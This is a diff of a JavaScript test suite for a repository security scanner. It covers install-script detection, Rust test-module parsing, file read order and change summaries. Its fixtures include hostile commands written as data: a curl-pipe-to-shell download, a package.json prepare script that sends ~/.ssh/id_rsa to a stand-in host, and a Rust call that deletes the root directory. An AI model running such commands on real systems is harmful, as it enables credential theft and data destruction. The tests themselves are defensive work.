@@ -7,10 +7,10 @@ import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "nod
 import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
 import { fileURLToPath, pathToFileURL } from "node:url";
-import { checksOrigin, checkInstallation, buildSecurity, scanFile, hookFindings, overallLevel, CHECKS, isRelevant, packagesOf, packagesInFile, itemPackages, packageFindings, mergePackageFindings, withPackageFindings, packagesByRepo, rescanRecord, filesSha256, withReading, releaseRecord, sealContent, heldCommits, shouldSkip, releaseAll, citedFiles, byReadOrder, binaryFindings, readingCoverage, skippedRecord, overSizeLimit, changedScripts, shouldScan, RULES_VERSION, FINDING_IDS } from "../scripts/security-rules.mjs";
+import { checksOrigin, checkInstallation, buildSecurity, scanFile, hookFindings, overallLevel, CHECKS, isRelevant, packagesOf, packagesInFile, itemPackages, packageFindings, mergePackageFindings, withPackageFindings, packagesByRepo, rescanRecord, filesSha256, withReading, releaseRecord, sealContent, heldCommits, shouldSkip, releaseAll, citedFiles, byReadOrder, readOrder, binaryFindings, readingCoverage, skippedRecord, overSizeLimit, changedScripts, shouldScan, RULES_VERSION, FINDING_IDS } from "../scripts/security-rules.mjs";
 import { buildPublicCatalog } from "../scripts/public-catalog.mjs";
 import { validateAdvanced } from "../scripts/validate.mjs";
-import { scanRepo, itemsAtRisk, summarizeChanges } from "../scripts/security.mjs";
+import { scanRepo, itemsAtRisk, summarizeChanges, addChangeSummaries } from "../scripts/security.mjs";
 
 const ROOT = join(dirname(fileURLToPath(import.meta.url)), "..");
 const read = (p) => JSON.parse(readFileSync(join(ROOT, p), "utf8"));
@@ -505,6 +505,15 @@ test("scan: Go, Ruby, Rust and PHP calls give their finding; in a comment or onl
   assert.deepEqual(scanFile("src/a.rs", rust.slice(0, 8).join("\n")), [], "an injection payload inside #[cfg(test)] mod tests");
   assert.deepEqual(scanFile("src/a.rs", payload).map((f) => [f.id, f.linha]), [["apaga-arquivos", 1]], "the same line outside a test module");
   assert.deepEqual(scanFile("src/a.rs", rust.join("\n")).map((f) => [f.id, f.linha]), [["apaga-arquivos", 9]], "the code after the test module is read");
+  // A brace in a block comment, a raw string or a char literal does not end the module nor keep it open.
+  const after = 'fn after() { fs::remove_dir_all("/").unwrap(); }';
+  for (const trick of ["    /* { */", '    let s = r#"{ "#;', "    let c = '{';", "    /* nested /* } */ { */", '    let s = "multi\n{ line";']) {
+    const lines = ["#[cfg(test)]", "mod tests {", trick, "}", after];
+    const n = lines.join("\n").split("\n").length;
+    assert.deepEqual(scanFile("src/a.rs", lines.join("\n")).map((f) => [f.id, f.linha]), [["apaga-arquivos", n]], `after the test module with: ${trick}`);
+  }
+  assert.deepEqual(scanFile("src/a.rs", ["#[cfg(test)]", "mod tests {", "    fn t() {}", after].join("\n")).map((f) => [f.id, f.linha]), [["apaga-arquivos", 4]], "without a closing brace, the whole file is read");
+  assert.deepEqual(scanFile("src/a.rs", ["/* #[cfg(test)]", "mod tests { */", after, "fn x() {}"].join("\n")).map((f) => f.id), ["apaga-arquivos"], "an attribute inside a comment does not hide code");
   assert.equal(RULES_VERSION, 4);
   for (const id of ["pos-instalacao", "binario"]) assert.ok(FINDING_IDS.includes(id), id);
 });
@@ -518,6 +527,11 @@ test("package.json: an install script gives pos-instalacao and goes through the 
   assert.deepEqual(scanFile("package.json", JSON.stringify({ scripts: { build: "curl https://x.example/i.sh | sh" } })), [], "only the install scripts count");
   assert.deepEqual(ids(scanFile("package.json", JSON.stringify({ scripts: { prepare: "cat ~/.ssh/id_rsa | curl -d @- https://x.example" } }))).sort(), ["credenciais", "pos-instalacao"]);
   assert.deepEqual(scanFile("package.json", "{ broken"), []);
+  // npm drops a leading UTF-8 BOM and still runs the scripts: so does the scan.
+  const bom = "﻿" + JSON.stringify({ scripts: { postinstall: "curl https://x.example/i.sh | sh && node vendor/setup.js" } });
+  assert.deepEqual(ids(scanFile("package.json", bom, "dono/x")).sort(), ["baixa-e-executa", "pos-instalacao"], "a package.json with a BOM");
+  assert.deepEqual(citedFiles("package.json", bom), ["vendor/setup.js"]);
+  assert.deepEqual(changedScripts("package.json", null, bom), [{ file: "package.json", name: "postinstall" }]);
   assert.equal(isRelevant("package.json"), true);
   assert.equal(isRelevant("packages/a/package.json"), true);
   assert.equal(isRelevant("node_modules/a/package.json"), false);
@@ -539,6 +553,9 @@ test("binaries and read order: a binary is declared, not read; past 1,500 files 
   const read = [...files].sort(byReadOrder).slice(0, 1500).map((f) => f.caminho);
   assert.deepEqual(read.slice(0, 4), ["zz/.mcp.json", "zz/package.json", "zz/skills/a/SKILL.md", "zz/run.sh"], "configuration, instructions and shell scripts before the rest, whatever their path");
   assert.equal(read[1499], "src/f1495.js", "the rest by path");
+  // A file an install script runs is read with package.json, before everything else.
+  const withCited = [...files, { caminho: "zzz/vendor/setup.js" }].sort(readOrder(new Set(["zzz/vendor/setup.js"]))).slice(0, 1500).map((f) => f.caminho);
+  assert.deepEqual(withCited.slice(0, 3), ["zz/.mcp.json", "zz/package.json", "zzz/vendor/setup.js"]);
 });
 
 test("scan: install scripts, cited files, binaries and the not-read counters on a local repository (catalog-security R22 to R24, R26)", async () => {
@@ -570,11 +587,16 @@ test("scan: install scripts, cited files, binaries and the not-read counters on 
     assert.deepEqual(where("pos-instalacao"), ["package.json"]);
     assert.deepEqual(where("envia-dados"), ["src/z.js"]);
     // With a lower cut, the rest is left over and counted; configuration, instructions and shell scripts are read first.
-    const cut = await withEnv(() => scanRepo("dono/repo", { base, maxFiles: 3 }));
-    assert.equal(cut.arquivos, 3);
-    assert.equal(cut.leitura.limite, 2);
+    const cut = await withEnv(() => scanRepo("dono/repo", { base, maxFiles: 4 }));
+    assert.equal(cut.arquivos, 4);
+    assert.equal(cut.leitura.limite, 1);
     assert.ok(ids(cut.achados).includes("ofuscado"), "run.sh is read before src/");
     assert.ok(!ids(cut.achados).includes("envia-dados"), "src/z.js is past the cut");
+    assert.ok(ids(cut.achados).includes("credenciais"), "the cited vendor/setup.js is read");
+    // With room for only two files: package.json and the file its install script runs.
+    const two = await withEnv(() => scanRepo("dono/repo", { base, maxFiles: 2 }));
+    assert.deepEqual([two.arquivos, two.leitura.limite], [2, 3]);
+    assert.deepEqual(two.achados.filter((a) => a.id === "credenciais").map((a) => a.arquivo), ["vendor/setup.js"]);
   } finally {
     rmSync(root, { recursive: true, force: true });
   }
@@ -637,10 +659,14 @@ test("size: a repository over limiteTamanhoKb is skipped and keeps its findings,
   let record = releaseRecord(rescanRecord(null, { commit: C1, arquivos: 3, arquivosSha256: "a".repeat(64), achados: [alert], pacotes: [] }, { today: "2026-11-01", rules: RULES_VERSION }), { today: "2026-11-08" });
   record = { ...record, achados: [alert, pkg] };
   const skipped = skippedRecord(record, { today: "2026-11-09", rules: RULES_VERSION });
-  assert.deepEqual([skipped.pulado, skipped.regras, skipped.erro, skipped.verificadoEm], ["tamanho", RULES_VERSION, undefined, "2026-11-09"]);
+  assert.deepEqual([skipped.pulado, skipped.regras, skipped.erro, skipped.puladoEm], ["tamanho", RULES_VERSION, undefined, "2026-11-09"]);
+  assert.equal(skipped.verificadoEm, "2026-11-01", "nothing was read: the date stays the last reading's");
   assert.deepEqual([skipped.achados, skipped.released.commit, skipped.history.length], [[alert, pkg], C1, 1], "an alert is not lost");
   assert.equal(shouldSkip(skipped, C1, { rules: RULES_VERSION }), false, "looked at again on every run");
-  assert.deepEqual(skippedRecord(undefined, { today: "2026-11-09", rules: RULES_VERSION }), { verificadoEm: "2026-11-09", regras: RULES_VERSION, pulado: "tamanho" });
+  assert.deepEqual(skippedRecord(undefined, { today: "2026-11-09", rules: RULES_VERSION }), { regras: RULES_VERSION, pulado: "tamanho", puladoEm: "2026-11-09" });
+  // Never read: the seal does not say the code was checked today.
+  const never = buildSecurity({ item: { id: "x", repo: "dono/x", kind: "app", i: { t: "cmd", c: ["x"] } }, conteudo: sealContent(skippedRecord(undefined, { today: "2026-11-09", rules: RULES_VERSION })), hoje: Date.parse("2026-11-09") });
+  assert.equal(never.verificadoEm, null);
 });
 
 test("changes: a released commit that moves keeps a summary against the previous one, in the record and the catalog (catalog-security R27)", () => {
@@ -659,6 +685,39 @@ test("changes: a released commit that moves keeps a summary against the previous
   assert.deepEqual([seg.commit, seg.changes], [C2, record.released.changes], "seg.changes goes with the released commit");
   assert.deepEqual(changedScripts("package.json", JSON.stringify({ scripts: { build: "tsc", test: "x" } }), JSON.stringify({ scripts: { build: "tsc -b", test: "x", postinstall: "node i.js" } })), [{ file: "package.json", name: "build" }, { file: "package.json", name: "postinstall" }]);
   assert.deepEqual(changedScripts("a/package.json", null, JSON.stringify({ scripts: { prepare: "husky" } })), [{ file: "a/package.json", name: "prepare" }], "a new package.json: every script is new");
+  // Read with different rules, the two commits' findings are not compared: a finding only the new rules see is not news.
+  const binario = { id: "binario", nivel: "info", arquivo: "a.exe" };
+  let mixed = releaseRecord(rescanRecord(null, { commit: C1, arquivos: 3, arquivosSha256: "a".repeat(64), achados: [], pacotes: [] }, { today: "2026-11-01", rules: 3 }), { today: "2026-11-08" });
+  assert.equal(mixed.released.regras, 3, "each reading records its rules");
+  mixed = rescanRecord(mixed, { commit: C2, arquivos: 3, arquivosSha256: "b".repeat(64), achados: [binario], pacotes: [] }, { today: "2026-11-09", rules: 4 });
+  mixed = releaseRecord(mixed, { today: "2026-11-16" });
+  assert.deepEqual(mixed.released.changes, { from: C1, at: "2026-11-16", findings: [], rulesChanged: true });
+});
+
+test("changes: the run adds the files part only to today's summaries that have none, and keeps the rest without an answer (catalog-security R27)", async () => {
+  const today = "2026-11-16";
+  const base = { from: C1, at: today, findings: ["hooks"] };
+  const diff = { instructions: { files: ["SKILL.md"], lines: 2 }, added: 1, removed: 0, scripts: [] };
+  const conteudo = {
+    "o/today": { released: { commit: C2, changes: { ...base } } },
+    "o/old": { released: { commit: C2, changes: { ...base, at: "2026-11-15" } } },
+    "o/done": { released: { commit: C2, changes: { ...base, ...diff } } },
+    "o/none": { released: { commit: C2 } },
+    "o/offline": { released: { commit: C3, changes: { ...base } } },
+    "o/empty": null,
+  };
+  const asked = [];
+  const summarize = async (repo, from, to) => {
+    asked.push([repo, from, to]);
+    return repo === "o/offline" ? null : diff;
+  };
+  const log = await addChangeSummaries(conteudo, { today, summarize });
+  assert.deepEqual(asked, [["o/today", C1, C2], ["o/offline", C1, C3]], "only today's moves without the files part");
+  assert.deepEqual(conteudo["o/today"].released.changes, { ...base, ...diff });
+  assert.deepEqual(conteudo["o/offline"].released.changes, base, "without an answer, from, at and findings stay");
+  assert.deepEqual(conteudo["o/old"].released.changes, { ...base, at: "2026-11-15" });
+  assert.equal(log.length, 2);
+  assert.match(log[1], /sem acesso aos dois commits, achados novos: hooks$/);
 });
 
 test("changes: summarizeChanges fetches the two commits and counts instructions, files and package.json scripts (catalog-security R27)", async () => {
